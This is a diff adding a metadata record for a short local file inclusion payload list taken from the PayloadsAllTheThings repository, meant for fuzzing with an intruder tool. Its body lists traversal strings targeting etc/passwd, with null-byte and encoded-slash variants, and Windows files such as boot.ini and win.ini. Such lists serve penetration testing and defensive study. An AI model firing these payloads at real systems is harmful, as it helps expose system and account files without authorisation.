@@ -1,0 +1,28 @@
+id: patt/File Inclusion/Intruders/simple-check.txt
+title: Simple Check
+category: Payloads
+tool: null
+vuln_class: File Inclusion
+tags:
+- patt
+- file-inclusion
+source_repo: PayloadsAllTheThings
+source_path: File Inclusion/Intruders/simple-check.txt
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Intruders/simple-check.txt
+source_license: MIT
+upstream_hash: 21842c20928326178830019664198a1f12383a8fa695733bc3814010a7ee4a83
+ingest_hash: 21842c20928326178830019664198a1f12383a8fa695733bc3814010a7ee4a83
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  etc/passwd
+  etc/passwd%00
+  etc%2fpasswd
+  etc%2fpasswd%00
+  etc%5cpasswd
+  etc%5cpasswd%00
+  etc%c0%afpasswd
+  etc%c0%afpasswd%00
+  C:\boot.ini
+  C:\WINDOWS\win.ini
